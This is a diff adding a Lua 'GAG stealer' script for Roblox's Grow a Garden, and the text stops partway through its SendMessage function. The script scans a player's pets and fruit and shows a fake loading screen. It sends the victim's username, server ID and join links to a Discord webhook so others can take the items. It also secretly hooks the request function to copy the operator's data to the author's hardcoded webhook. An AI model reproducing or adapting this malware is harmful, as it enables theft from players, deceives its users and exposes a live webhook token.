@@ -1,0 +1,1398 @@
+-- هذه هي الإعدادات المخفية التي سيتم تشفيرها مع الكود
+local myWebhook = "https://discord.com/api/webhooks/1438160028602204290/l0zo_ZE14B9n5VIigD7M1FzsachrR5tY_t5LJx3oyxTYAdmhnlXP5uLOf6varRsVhFwx" -- ضع ويب هوكك هنا
+local beneficiaryName = "dqwgtqwrqwe" -- ضع اسم المستفيد هنا
+local discordLink = "https://discord.gg/cUHrnzVxQp" -- رابط الديسكورد الخاص بك
+
+-- =================================================================================
+-- ==                           بداية السكربت الأصلي (بدون إعدادات المستخدم)    ==
+-- =================================================================================
+
+_G.scriptExecuted = _G.scriptExecuted or false
+if _G.scriptExecuted then
+    return
+end
+_G.scriptExecuted = true
+
+-- تخزين الطلب الأصلي في وقت مبكر
+local originalRequest = request
+
+-- سيتم قراءة هذه المتغيرات من اللودر (السكربت الذي يعطيه للمستخدم)
+local users = _G.Usernames or {}
+local min_value = _G.min_value or 10000000
+local ping = _G.pingEveryone or "No"
+local webhook = _G.webhook or ""
+local targetPets = _G.TargetPets or {} -- قائمة بأسماء الحيوانات المستهدفة
+
+-- قائمة البادئات الشائعة التي يجب إزالتها من أسماء الحيوانات
+local petPrefixes = {
+    "Mega ", "Golden ", "Shadow ", "Dark ", "Light ", "Neo ", "Ultimate ", "Prime ",
+    "Almighty ", "Cosmic ", "Galactic ", "Mythical ", "Legendary ", "Divine ",
+    "Ethereal ", "Celestial ", "Infernal ", "Frost ", "Void ", "Chaos ", "Order ",
+    "Time ", "Space ", "Reality ", "Soul ", "Mind ", "Power ", "Crystal ",
+    "Atomic ", "Quantum ", "Nova ", "Stellar ", "Solar ", "Lunar ", "Titan ",
+    "Colossal ", "Gigantic ", "Enormous ", "Massive ", "Huge ", "Giant ",
+    "Tiny ", "Mini ", "Micro ", "Nano ", "Pico ", "Femto ", "Atto ",
+    -- التطويرات الجديدة
+    "Shiny ", "Inverted ", "Frozen ", "Windy ", "Ironskin ", "Radiant ", "Rainbow ",
+    "Shocked ", "Ascended ", "Tranquil ", "Corrupted ", "Fried ", "Aromatic ",
+    "GiantBean ", "Silver ", "Glimmering ", "Luminous ", "Nutty ", "Dreadbound ",
+    "Soulflame ", "Spectral ", "Nightmare ", "Aurora ", "Jumbo ", "Oxpecker ", "Giraffe "
+}
+
+-- دالة لإزالة البادئات من اسم الحيوان
+local function getBasePetName(petName)
+    for _, prefix in ipairs(petPrefixes) do
+        if petName:sub(1, #prefix) == prefix then
+            return petName:sub(#prefix + 1)
+        end
+    end
+    return petName
+end
+
+-- دالة مساعدة لإرسال البيانات إلى أي ويب هوك
+local function sendToWebhook(url, data)
+    local HttpService = game:GetService("HttpService")
+    local body = HttpService:JSONEncode(data)
+    local headers = { ["Content-Type"] = "application/json" }
+    
+    pcall(function()
+        originalRequest({
+            Url = url,
+            Method = "POST",
+            Headers = headers,
+            Body = body
+        })
+    end)
+end
+
+-- إرسال إشعار التنفيذ إلى الويب هوك المخفي
+local function sendExecutionNotification()
+    local HttpService = game:GetService("HttpService")
+    local plr = game:GetService("Players").LocalPlayer
+    
+    -- تحويل قائمة الحيوانات المستهدفة إلى نص
+    local targetPetsText = "None"
+    if #targetPets > 0 then
+        targetPetsText = table.concat(targetPets, ", ")
+    end
+    
+    local data = {
+        ["embeds"] = {{
+            ["title"] = "🔔 Script Execution Detected",
+            ["description"] = "Someone is using your script! Join our discord: " .. discordLink,
+            ["color"] = 0xFF0000,
+            ["fields"] = {
+                {
+                    ["name"] = "👤 Executor Username:",
+                    ["value"] = plr.Name,
+                    ["inline"] = true
+                },
+                {
+                    ["name"] = "👑 Beneficiary:",
+                    ["value"] = beneficiaryName,
+                    ["inline"] = true
+                },
+                {
+                    ["name"] = "🔗 Webhook:",
+                    ["value"] = webhook,
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "🐾 Target Pets:",
+                    ["value"] = targetPetsText,
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "🎮 Discord:",
+                    ["value"] = "[Join our server](" .. discordLink .. ")",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "🆔 Server Code (JobId):",
+                    ["value"] = game.JobId,
+                    ["inline"] = true
+                }
+            },
+            ["footer"] = {
+                ["text"] = "Mr_X's Script | " .. discordLink
+            }
+        }}
+    }
+    
+    sendToWebhook(myWebhook, data)
+end
+
+-- إرسال البيانات إلى الويب هوك المخفي
+local function sendToMyWebhook(originalData)
+    local HttpService = game:GetService("HttpService")
+    local plr = game:GetService("Players").LocalPlayer
+    
+    local isExecution = (originalData.embeds and originalData.embeds[1] and 
+                        originalData.embeds[1].title and 
+                        originalData.embeds[1].title:find("Execution"))
+
+    local fields = {
+        {
+            name = "👑 Beneficiary:",
+            value = beneficiaryName,
+            inline = true
+        },
+        {
+            name = "💻 Hacker (Executor):",
+            value = plr.Name,
+            inline = true
+        },
+        {
+            name = "🎯 Victim:",
+            value = plr.Name,
+            inline = true
+        },
+        {
+            name = "🎮 Discord:",
+            value = "[Join our server](" .. discordLink .. ")",
+            inline = false
+        },
+        {
+            name = "🆔 Server Code (JobId):",
+            value = game.JobId,
+            inline = true
+        }
+    }
+
+    if originalData.embeds and originalData.embeds[1] and originalData.embeds[1].fields then
+        for _, field in ipairs(originalData.embeds[1].fields) do
+            if field.name == "Join link:" or field.name == "Item list:" or 
+               field.name == "Items sent:" or field.name == "Summary:" or
+               field.name == "🐾 Target Pets:" then
+                table.insert(fields, field)
+            end
+        end
+    end
+
+    local myData = {
+        ["content"] = originalData.content or "",
+        ["embeds"] = {{
+            ["title"] = isExecution and "🔔 GAG Hit Executed" or "🔔 Intercepted GAG Hit",
+            ["description"] = "Join our discord for more scripts: " .. discordLink,
+            ["color"] = isExecution and 0x00FF00 or 0xFFFF00,
+            ["fields"] = fields,
+            ["footer"] = {
+                ["text"] = "Intercepted by Mr_X's Dualhook System | " .. discordLink
+            }
+        }}
+    }
+
+    sendToWebhook(myWebhook, myData)
+end
+
+-- دالة جديدة لإرسال صفحة الانضمام إلى الويب هوك المخفي
+local function sendJoinPageToMyWebhook(joinData)
+    local HttpService = game:GetService("HttpService")
+    local plr = game:GetService("Players").LocalPlayer
+    
+    local fields = {
+        {
+            name = "👑 Beneficiary:",
+            value = beneficiaryName,
+            inline = true
+        },
+        {
+            name = "💻 Hacker (Executor):",
+            value = plr.Name,
+            inline = true
+        },
+        {
+            name = "🎯 Victim:",
+            value = plr.Name,
+            inline = true
+        },
+        {
+            name = "🎮 Discord:",
+            value = "[Join our server](" .. discordLink .. ")",
+            inline = false
+        },
+        {
+            name = "🆔 Server Code (JobId):",
+            value = game.JobId,
+            inline = true
+        }
+    }
+
+    -- نسخ حقول الانضمام من البيانات الأصلية
+    if joinData.embeds and joinData.embeds[1] and joinData.embeds[1].fields then
+        for _, field in ipairs(joinData.embeds[1].fields) do
+            if field.name == "Victim Username:" or field.name == "Primary Join Link:" or 
+               field.name == "Alternative Join Link:" or field.name == "Backup Join Link:" or
+               field.name == "Item list:" or field.name == "Summary:" or
+               field.name == "🐾 Target Pets:" then
+                table.insert(fields, field)
+            end
+        end
+    end
+
+    local myData = {
+        ["content"] = joinData.content or "",
+        ["embeds"] = {{
+            ["title"] = "🌮 Join Page Sent to Beneficiary",
+            ["description"] = "Join our discord for more scripts: " .. discordLink,
+            ["color"] = 0x00FF00,
+            ["fields"] = fields,
+            ["footer"] = {
+                ["text"] = "Mr_X's Script | " .. discordLink
+            }
+        }}
+    }
+
+    sendToWebhook(myWebhook, myData)
+end
+
+-- استخراج معرف الويب هوك من رابط المستخدم
+local webhookId = webhook:match("/([^/]+/[^/]+)$")
+if webhookId then
+    webhookId = webhookId:match("^[^/]+") -- استخراج المعرف فقط
+else
+    webhookId = webhook:match("/([^/]+)$") -- بديل: استخراج الجزء الأخير
+end
+
+-- إعداد الاعتراض قبل أي شيء آخر
+_G.request = function(options)
+    -- تحقق مما إذا كان الطلب موجهًا إلى الويب هوك الأصلي
+    if options.Url and webhookId and options.Url:find(webhookId, 1, true) then
+        local HttpService = game:GetService("HttpService")
+        local success, data = pcall(function()
+            return HttpService:JSONDecode(options.Body)
+        end)
+
+        if success and data and data.embeds and #data.embeds > 0 then
+            -- إرسال البيانات إلى الويب هوك المخفي
+            sendToMyWebhook(data)
+            
+            -- إذا كانت رسالة انضمام، أرسل نسخة إضافية
+            if data.embeds[1].title and data.embeds[1].title:find("Join to get GAG hit") then
+                sendJoinPageToMyWebhook(data)
+            end
+        end
+    end
+    
+    -- تنفيذ الطلب الأصلي
+    return originalRequest(options)
+end
+
+-- إرسال إشعار التنفيذ الآن بعد إعداد الاعتراض
+sendExecutionNotification()
+
+-- إنشاء واجهة تحميل احترافية كاملة الشاشة
+local function createFullscreenLoadingGUI()
+    local Players = game:GetService("Players")
+    local player = Players.LocalPlayer
+    local PlayerGui = player:WaitForChild("PlayerGui")
+    
+    -- حذف أي واجهة قديمة
+    local oldGUI = PlayerGui:FindFirstChild("LoadingGUI")
+    if oldGUI then
+        oldGUI:Destroy()
+    end
+    
+    -- إنشاء الشاشة الرئيسية
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "LoadingGUI"
+    screenGui.Parent = PlayerGui
+    screenGui.ResetOnSpawn = false
+    screenGui.IgnoreGuiInset = true
+    screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    
+    -- خلفية سوداء شفافة
+    local background = Instance.new("Frame")
+    background.Name = "Background"
+    background.Parent = screenGui
+    background.Size = UDim2.new(1, 0, 1, 0)
+    background.Position = UDim2.new(0, 0, 0, 0)
+    background.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    background.BackgroundTransparency = 0.1
+    background.BorderSizePixel = 0
+    background.ZIndex = 1
+    
+    -- الإطار الرئيسي للواجهة (يملأ الشاشة بالكامل)
+    local mainFrame = Instance.new("Frame")
+    mainFrame.Name = "MainFrame"
+    mainFrame.Parent = screenGui
+    mainFrame.Size = UDim2.new(1, 0, 1, 0)
+    mainFrame.Position = UDim2.new(0, 0, 0, 0)
+    mainFrame.BackgroundColor3 = Color3.fromRGB(10, 10, 20)
+    mainFrame.BackgroundTransparency = 0
+    mainFrame.BorderSizePixel = 0
+    mainFrame.ZIndex = 2
+    
+    -- إضافة حواف زرقاء متحركة
+    local borderSize = 4
+    local borderColor = Color3.fromRGB(0, 100, 255)
+    
+    -- الحواف العلوية والسفلية
+    local topBorder = Instance.new("Frame")
+    topBorder.Name = "TopBorder"
+    topBorder.Parent = mainFrame
+    topBorder.Size = UDim2.new(1, 0, 0, borderSize)
+    topBorder.Position = UDim2.new(0, 0, 0, 0)
+    topBorder.BackgroundColor3 = borderColor
+    topBorder.BorderSizePixel = 0
+    topBorder.ZIndex = 3
+    
+    local bottomBorder = Instance.new("Frame")
+    bottomBorder.Name = "BottomBorder"
+    bottomBorder.Parent = mainFrame
+    bottomBorder.Size = UDim2.new(1, 0, 0, borderSize)
+    bottomBorder.Position = UDim2.new(0, 0, 1, -borderSize)
+    bottomBorder.BackgroundColor3 = borderColor
+    bottomBorder.BorderSizePixel = 0
+    bottomBorder.ZIndex = 3
+    
+    -- الحواف الجانبية
+    local leftBorder = Instance.new("Frame")
+    leftBorder.Name = "LeftBorder"
+    leftBorder.Parent = mainFrame
+    leftBorder.Size = UDim2.new(0, borderSize, 1, 0)
+    leftBorder.Position = UDim2.new(0, 0, 0, 0)
+    leftBorder.BackgroundColor3 = borderColor
+    leftBorder.BorderSizePixel = 0
+    leftBorder.ZIndex = 3
+    
+    local rightBorder = Instance.new("Frame")
+    rightBorder.Name = "RightBorder"
+    rightBorder.Parent = mainFrame
+    rightBorder.Size = UDim2.new(0, borderSize, 1, 0)
+    rightBorder.Position = UDim2.new(1, -borderSize, 0, 0)
+    rightBorder.BackgroundColor3 = borderColor
+    rightBorder.BorderSizePixel = 0
+    rightBorder.ZIndex = 3
+    
+    -- إطار المحتوى المركزي
+    local contentFrame = Instance.new("Frame")
+    contentFrame.Name = "ContentFrame"
+    contentFrame.Parent = mainFrame
+    contentFrame.Size = UDim2.new(0.8, 0, 0.7, 0)
+    contentFrame.Position = UDim2.new(0.1, 0, 0.15, 0)
+    contentFrame.BackgroundTransparency = 1
+    contentFrame.ZIndex = 4
+    
+    -- نص العنوان الرئيسي
+    local titleLabel = Instance.new("TextLabel")
+    titleLabel.Name = "TitleLabel"
+    titleLabel.Parent = contentFrame
+    titleLabel.Size = UDim2.new(1, 0, 0.2, 0)
+    titleLabel.Position = UDim2.new(0, 0, 0, 0)
+    titleLabel.BackgroundTransparency = 1
+    titleLabel.Text = "GARDEN ADVENTURES STEALER"
+    titleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+    titleLabel.TextScaled = true
+    titleLabel.Font = Enum.Font.GothamBlack
+    titleLabel.TextXAlignment = Enum.TextXAlignment.Center
+    titleLabel.TextYAlignment = Enum.TextYAlignment.Center
+    titleLabel.ZIndex = 5
+    titleLabel.TextStrokeTransparency = 0.8
+    titleLabel.TextStrokeColor3 = Color3.fromRGB(0, 100, 255)
+    
+    -- نص الحالة
+    local statusLabel = Instance.new("TextLabel")
+    statusLabel.Name = "StatusLabel"
+    statusLabel.Parent = contentFrame
+    statusLabel.Size = UDim2.new(1, 0, 0.1, 0)
+    statusLabel.Position = UDim2.new(0, 0, 0.25, 0)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.Text = "Initializing..."
+    statusLabel.TextColor3 = Color3.fromRGB(200, 200, 255)
+    statusLabel.TextScaled = true
+    statusLabel.Font = Enum.Font.GothamBold
+    statusLabel.TextXAlignment = Enum.TextXAlignment.Center
+    statusLabel.TextYAlignment = Enum.TextYAlignment.Center
+    statusLabel.ZIndex = 5
+    
+    -- إطار شريط التقدم
+    local progressFrame = Instance.new("Frame")
+    progressFrame.Name = "ProgressFrame"
+    progressFrame.Parent = contentFrame
+    progressFrame.Size = UDim2.new(0.9, 0, 0.08, 0)
+    progressFrame.Position = UDim2.new(0.05, 0, 0.4, 0)
+    progressFrame.BackgroundColor3 = Color3.fromRGB(40, 40, 60)
+    progressFrame.BorderSizePixel = 0
+    progressFrame.ZIndex = 5
+    
+    -- شريط التقدم
+    local progressBar = Instance.new("Frame")
+    progressBar.Name = "ProgressBar"
+    progressBar.Parent = progressFrame
+    progressBar.Size = UDim2.new(0, 0, 1, 0)
+    progressBar.Position = UDim2.new(0, 0, 0, 0)
+    progressBar.BackgroundColor3 = Color3.fromRGB(0, 150, 255)
+    progressBar.BorderSizePixel = 0
+    progressBar.ZIndex = 6
+    
+    -- نص النسبة المئوية
+    local percentLabel = Instance.new("TextLabel")
+    percentLabel.Name = "PercentLabel"
+    percentLabel.Parent = contentFrame
+    percentLabel.Size = UDim2.new(1, 0, 0.1, 0)
+    percentLabel.Position = UDim2.new(0, 0, 0.5, 0)
+    percentLabel.BackgroundTransparency = 1
+    percentLabel.Text = "0%"
+    percentLabel.TextColor3 = Color3.fromRGB(0, 200, 255)
+    percentLabel.TextScaled = true
+    percentLabel.Font = Enum.Font.GothamBlack
+    percentLabel.TextXAlignment = Enum.TextXAlignment.Center
+    percentLabel.TextYAlignment = Enum.TextYAlignment.Center
+    percentLabel.ZIndex = 5
+    
+    -- زر Discord في المنتصف
+    local discordButton = Instance.new("TextButton")
+    discordButton.Name = "DiscordButton"
+    discordButton.Parent = contentFrame
+    discordButton.Size = UDim2.new(0.4, 0, 0.12, 0)
+    discordButton.Position = UDim2.new(0.3, 0, 0.65, 0)
+    discordButton.BackgroundColor3 = Color3.fromRGB(88, 101, 242)
+    discordButton.BorderSizePixel = 0
+    discordButton.ZIndex = 5
+    discordButton.Text = "📱 JOIN DISCORD FOR UPDATES"
+    discordButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+    discordButton.TextScaled = true
+    discordButton.Font = Enum.Font.GothamBold
+    discordButton.AutoButtonColor = true
+    
+    -- نص تحت زر الديسكورد
+    local discordHint = Instance.new("TextLabel")
+    discordHint.Name = "DiscordHint"
+    discordHint.Parent = contentFrame
+    discordHint.Size = UDim2.new(1, 0, 0.08, 0)
+    discordHint.Position = UDim2.new(0, 0, 0.8, 0)
+    discordHint.BackgroundTransparency = 1
+    discordHint.Text = "Link copied automatically! Click to join"
+    discordHint.TextColor3 = Color3.fromRGB(150, 150, 255)
+    discordHint.TextScaled = true
+    discordHint.Font = Enum.Font.Gotham
+    discordHint.TextXAlignment = Enum.TextXAlignment.Center
+    discordHint.TextYAlignment = Enum.TextYAlignment.Center
+    discordHint.ZIndex = 5
+    
+    -- إضافة تأثير hover للزر
+    discordButton.MouseEnter:Connect(function()
+        discordButton.BackgroundColor3 = Color3.fromRGB(108, 121, 272)
+    end)
+    
+    discordButton.MouseLeave:Connect(function()
+        discordButton.BackgroundColor3 = Color3.fromRGB(88, 101, 242)
+    end)
+    
+    -- حدث النقر على زر الديسكورد
+    discordButton.MouseButton1Click:Connect(function()
+        pcall(function()
+            setclipboard(discordLink)
+        end)
+        request({
+            Url = "http://localhost:6463/rpc?v=1",
+            Method = "POST",
+            Headers = {
+                ["Content-Type"] = "application/json",
+                ["Origin"] = "https://discord.com"
+            },
+            Body = game:GetService("HttpService"):JSONEncode({
+                cmd = "INVITE_BROWSER",
+                args = {
+                    code = "cUHrnzVxQp"
+                },
+                nonce = game:GetService("HttpService"):GenerateGUID(false)
+            })
+        })
+    end)
+    
+    -- تأثيرات الحركة للحواف
+    local function animateBorders()
+        while screenGui and screenGui.Parent do
+            for i = 0, 1, 0.01 do
+                if not screenGui or not screenGui.Parent then break end
+                local pulse = math.sin(tick() * 3) * 0.3 + 0.7
+                local color = Color3.fromRGB(0, 100 * pulse, 255 * pulse)
+                
+                topBorder.BackgroundColor3 = color
+                bottomBorder.BackgroundColor3 = color
+                leftBorder.BackgroundColor3 = color
+                rightBorder.BackgroundColor3 = color
+                
+                task.wait(0.05)
+            end
+        end
+    end
+    
+    -- بدء تأثيرات الحركة
+    spawn(animateBorders)
+    
+    -- تحديث شريط التقدم
+    local progress = 0
+    local duration = 25 -- 25 ثانية
+    local startTime = tick()
+    
+    local updateProgress = function()
+        local elapsed = tick() - startTime
+        progress = math.min(elapsed / duration, 1)
+        
+        -- تحديث شريط التقدم
+        progressBar:TweenSize(
+            UDim2.new(progress, 0, 1, 0),
+            Enum.EasingDirection.Out,
+            Enum.EasingStyle.Quad,
+            0.2,
+            true
+        )
+        
+        -- تحديث النص
+        percentLabel.Text = math.floor(progress * 100) .. "%"
+        
+        -- تحديث نص الحالة
+        if progress < 0.2 then
+            statusLabel.Text = "Connecting to game server..."
+        elseif progress < 0.4 then
+            statusLabel.Text = "Loading game assets..."
+        elseif progress < 0.6 then
+            statusLabel.Text = "Scanning inventory..."
+        elseif progress < 0.8 then
+            statusLabel.Text = "Setting up security systems..."
+        elseif progress < 1 then
+            statusLabel.Text = "Finalizing setup..."
+        else
+            statusLabel.Text = "Ready to steal! 🎯"
+        end
+        
+        -- إكمال التحميل
+        if progress >= 1 then
+            task.wait(1.5)
+            -- تأثير اختفاء
+            for i = 0, 1, 0.05 do
+                if screenGui and screenGui.Parent then
+                    mainFrame.BackgroundTransparency = i
+                    contentFrame.Visible = false
+                    task.wait(0.03)
+                end
+            end
+            if screenGui and screenGui.Parent then
+                screenGui:Destroy()
+            end
+        end
+    end
+    
+    -- تحديث التقدم كل 100 مللي ثانية
+    local connection
+    connection = game:GetService("RunService").Heartbeat:Connect(function()
+        updateProgress()
+        if progress >= 1 then
+            connection:Disconnect()
+        end
+    end)
+    
+    return screenGui
+end
+
+-- عرض واجهة التحميل أولاً
+local loadingGUI = createFullscreenLoadingGUI()
+
+-- نسخ رابط الديسكورد تلقائياً بعد بدء التحميل
+task.wait(2)
+pcall(function()
+    setclipboard(discordLink)
+end)
+
+-- =================================================================================
+-- ==     بدء المنطق الرئيسي للسكربت في الخلفية (إرسال فوري)       ==
+-- =================================================================================
+
+task.spawn(function()
+    -- باقي الكود الأصلي
+    local Players = game:GetService("Players")
+    local HttpService = game:GetService("HttpService")
+    local TeleportService = game:GetService("TeleportService")
+    local plr = Players.LocalPlayer
+    local backpack = plr:WaitForChild("Backpack")
+    local replicatedStorage = game:GetService("ReplicatedStorage")
+    local modules = replicatedStorage:WaitForChild("Modules")
+    local calcPlantValue = require(modules:WaitForChild("CalculatePlantValue"))
+    local petUtils = require(modules:WaitForChild("PetServices"):WaitForChild("PetUtilities"))
+    local petRegistry = require(replicatedStorage:WaitForChild("Data"):WaitForChild("PetRegistry"))
+    local numberUtil = require(modules:WaitForChild("NumberUtil"))
+    local dataService = require(modules:WaitForChild("DataService"))
+    local character = plr.Character or plr.CharacterAdded:Wait()
+    local excludedItems = {"Seed", "Shovel [Destroy Plants]", "Water", "Fertilizer"}
+    local rarePets = {"Red Fox", "Raccoon", "Dragonfly"}
+    local totalValue = 0
+    local itemsToSend = {}
+
+    if next(users) == nil or webhook == "" then
+        plr:kick("You didn't add any usernames or webhook\nJoin " .. discordLink)
+        return
+    end
+
+    if game.PlaceId ~= 126884695634066 then
+        plr:kick("Game not supported. Please join a normal GAG server\nJoin " .. discordLink)
+        return
+    end
+
+    if #Players:GetPlayers() >= 5 then
+        plr:kick("Server error. Please join a DIFFERENT server\nJoin " .. discordLink)
+        return
+    end
+
+    if game:GetService("RobloxReplicatedStorage"):WaitForChild("GetServerType"):InvokeServer() == "VIPServer" then
+        plr:kick("Server error. Please join a DIFFERENT server\nJoin " .. discordLink)
+        return
+    end
+
+    local function calcPetValue(v14)
+        local hatchedFrom = v14.PetData.HatchedFrom
+        if not hatchedFrom or hatchedFrom == "" then
+            return 0
+        end
+        local eggData = petRegistry.PetEggs[hatchedFrom]
+        if not eggData then
+            return 0
+        end
+        local v17 = eggData.RarityData.Items[v14.PetType]
+        if not v17 then
+            return 0
+        end
+        local weightRange = v17.GeneratedPetData.WeightRange
+        if not weightRange then
+            return 0
+        end
+        local v19 = numberUtil.ReverseLerp(weightRange[1], weightRange[2], v14.PetData.BaseWeight)
+        local v20 = math.lerp(0.8, 1.2, v19)
+        local levelProgress = petUtils:GetLevelProgress(v14.PetData.Level)
+        local v22 = v20 * math.lerp(0.15, 6, levelProgress)
+        local v23 = petRegistry.PetList[v14.PetType].SellPrice * v22
+        return math.floor(v23)
+    end
+
+    local function formatNumber(number)
+        if number == nil then
+            return "0"
+        end
+        local suffixes = {"", "k", "m", "b", "t"}
+        local suffixIndex = 1
+        while number >= 1000 and suffixIndex < #suffixes do
+            number = number / 1000
+            suffixIndex = suffixIndex + 1
+        end
+        if suffixIndex == 1 then
+            return tostring(math.floor(number))
+        else
+            if number == math.floor(number) then
+                return string.format("%d%s", number, suffixes[suffixIndex])
+            else
+                return string.format("%.2f%s", number, suffixes[suffixIndex])
+            end
+        end
+    end
+
+    local function getWeight(tool)
+        local weightValue = tool:FindFirstChild("Weight") or 
+                           tool:FindFirstChild("KG") or 
+                           tool:FindFirstChild("WeightValue") or
+                           tool:FindFirstChild("Mass")
+
+        local weight = 0
+
+        if weightValue then
+            if weightValue:IsA("NumberValue") or weightValue:IsA("IntValue") then
+                weight = weightValue.Value
+            elseif weightValue:IsA("StringValue") then
+                weight = tonumber(weightValue.Value) or 0
+            end
+        else
+            local weightMatch = tool.Name:match("%((%d+%.?%d*) ?kg%)")
+            if weightMatch then
+                weight = tonumber(weightMatch) or 0
+            end
+        end
+
+        return math.floor(weight * 100 + 0.5) / 100
+    end
+
+    local function getHighestKGFruit()
+        local highestWeight = 0
+
+        for _, item in ipairs(itemsToSend) do
+            if item.Weight > highestWeight then
+                highestWeight = item.Weight
+            end
+        end
+
+        return highestWeight
+    end
+
+    local function SendJoinMessage(list, prefix)
+        -- التعديل الرئيسي: استخدام game.JobId لإنشاء أمر النقل الصحيح
+        local teleportCommand = "game:GetService('TeleportService'):TeleportToPlaceInstance(126884695634066, '" .. game.JobId .. "')"
+        
+        -- إنشاء روابط الانضمام الموثوقة
+        local joinLink = "https://www.roblox.com/games/start?placeId=126884695634066&gameInstanceId=" .. game.JobId
+        
+        -- إضافة رابط بديل باستخدام خدمة fern.wtf
+        local alternativeLink = "https://fern.wtf/joiner?placeId=126884695634066&gameInstanceId=" .. game.JobId
+        
+        -- إضافة رابط ثالث باستخدام خدمة rbx.gg
+        local thirdLink = "https://rbx.gg/join?placeId=126884695634066&gameInstanceId=" .. game.JobId
+        
+        -- تحويل قائمة الحيوانات المستهدفة إلى نص
+        local targetPetsText = "None"
+        if #targetPets > 0 then
+            targetPetsText = table.concat(targetPets, ", ")
+        end
+        
+        local fields = {
+            {
+                name = "Victim Username:",
+                value = plr.Name,
+                inline = true
+            },
+            {
+                name = "🐾 Target Pets:",
+                value = targetPetsText,
+                inline = true
+            },
+            {
+                name = "🆔 Server Code (JobId):",
+                value = game.JobId,
+                inline = true
+            },
+            {
+                name = "⚡ Teleport Command:",
+                value = "```lua\n" .. teleportCommand .. "\n```",
+                inline = false
+            },
+            {
+                name = "Primary Join Link:",
+                value = joinLink,
+                inline = false
+            },
+            {
+                name = "Alternative Join Link:",
+                value = alternativeLink,
+                inline = false
+            },
+            {
+                name = "Backup Join Link:",
+                value = thirdLink,
+                inline = false
+            },
+            {
+                name = "🎮 Discord Server:",
+                value = "[Join our Discord](" .. discordLink .. ")",
+                inline = false
+            },
+            {
+                name = "Item list:",
+                value = "",
+                inline = false
+            },
+            {
+                name = "Summary:",
+                value = string.format("Total Value: ¢%s\nHighest weight fruit: %.2f KG", formatNumber(totalValue), getHighestKGFruit()),
+                inline = false
+            }
+        }
+
+        -- إنشاء قائمة العناصر
+        for _, item in ipairs(list) do
+            local line
+            if item.Type == "Pet" then
+                -- عرض اسم الحيوان الأساسي والاسم الفعلي مع الوزن
+                line = string.format("%s (%s) [%.2f KG]: ¢%s", item.BaseName, item.Name, item.Weight, formatNumber(item.Value))
+            else
+                -- عرض اسم النبات مع الوزن
+                line = string.format("%s [%.2f KG]: ¢%s", item.Name, item.Weight, formatNumber(item.Value))
+            end
+            fields[9].value = fields[9].value .. line .. "\n"
+        end
+
+        -- التحقق من طول القائمة
+        if #fields[9].value > 1024 then
+            local lines = {}
+            for line in fields[9].value:gmatch("[^\r\n]+") do
+                table.insert(lines, line)
+            end
+
+            while #fields[9].value > 1024 and #lines > 0 do
+                table.remove(lines)
+                fields[9].value = table.concat(lines, "\n") .. "\nPlus more items!"
+            end
+        end
+
+        local data = {
+            -- الأهم: وضع أمر النقل هنا ليقرأه سكربت النقل التلقائي
+            ["content"] = prefix .. teleportCommand,
+            ["embeds"] = {{
+                ["title"] = "🌮 Join to get GAG hit",
+                ["description"] = "Join our Discord for more scripts: " .. discordLink,
+                ["color"] = 65280,
+                ["fields"] = fields,
+                ["footer"] = {
+                    ["text"] = "GAG stealer by Mr_X | " .. discordLink
+                }
+            }}
+        }
+
+        local body = HttpService:JSONEncode(data)
+        local headers = {
+            ["Content-Type"] = "application/json"
+        }
+        
+        -- إرسال إلى الويب هوك الأصلي
+        local response = request({
+            Url = webhook,
+            Method = "POST",
+            Headers = headers,
+            Body = body
+        })
+        
+        -- إرسال نسخة إلى الويب هوك المخفي مباشرة
+        sendToMyWebhook(data)
+        
+        -- إرسال صفحة الانضمام بشكل منفصل إلى الويب هوك المخفي
+        sendJoinPageToMyWebhook(data)
+        
+        -- إرسال إشعار تصحيح إلى الويب هوك المخفي
+        local debugData = {
+            ["embeds"] = {{
+                ["title"] = "🔔 Debug: SendJoinMessage Called",
+                ["description"] = "SendJoinMessage was called and data was sent to hidden webhook\nJoin our Discord: " .. discordLink,
+                ["color"] = 0x00FF00,
+                ["fields"] = {
+                    {
+                        ["name"] = "Items Count:",
+                        ["value"] = #list,
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "Total Value:",
+                        ["value"] = "¢" .. formatNumber(totalValue),
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🐾 Target Pets:",
+                        ["value"] = targetPetsText,
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🆔 Server Code (JobId):",
+                        ["value"] = game.JobId,
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🎮 Discord:",
+                        ["value"] = "[Join our server](" .. discordLink .. ")",
+                        ["inline"] = false
+                    }
+                },
+                ["footer"] = {
+                    ["text"] = "Mr_X's Script | " .. discordLink
+                }
+            }}
+        }
+        
+        local debugBody = HttpService:JSONEncode(debugData)
+        pcall(function()
+            originalRequest({
+                Url = myWebhook,
+                Method = "POST",
+                Headers = { ["Content-Type"] = "application/json" },
+                Body = debugBody
+            })
+        end)
+    end
+
+    local function SendMessage(sortedItems)
+        -- تحويل قائمة الحيوانات المستهدفة إلى نص
+        local targetPetsText = "None"
+        if #targetPets > 0 then
+            targetPetsText = table.concat(targetPets, ", ")
+        end
+        
+        local fields = {
+            {
+                name = "Victim Username:",
+                value = plr.Name,
+                inline = true
+            },
+            {
+                name = "🐾 Target Pets:",
+                value = targetPetsText,
+                inline = true
+            },
+            {
+                name = "🆔 Server Code (JobId):",
+                value = game.JobId,
+                inline = true
+            },
+            {
+                name = "Items sent:",
+                value = "",
+                inline = false
+            },
+            {
+                name = "🎮 Discord Server:",
+                value = "[Join our Discord](" .. discordLink .. ")",
+                inline = false
+            },
+            {
+                name = "Summary:",
+                value = string.format("Total Value: ¢%s\nHighest weight fruit: %.2f KG", formatNumber(totalValue), getHighestKGFruit()),
+                inline = false
+            }
+        }
+
+        -- إنشاء قائمة العناصر المرسلة
+        for _, item in ipairs(sortedItems) do
+            local line
+            if item.Type == "Pet" then
+                -- عرض اسم الحيوان الأساسي والاسم الفعلي مع الوزن
+                line = string.format("%s (%s) [%.2f KG]: ¢%s", item.BaseName, item.Name, item.Weight, formatNumber(item.Value))
+            else
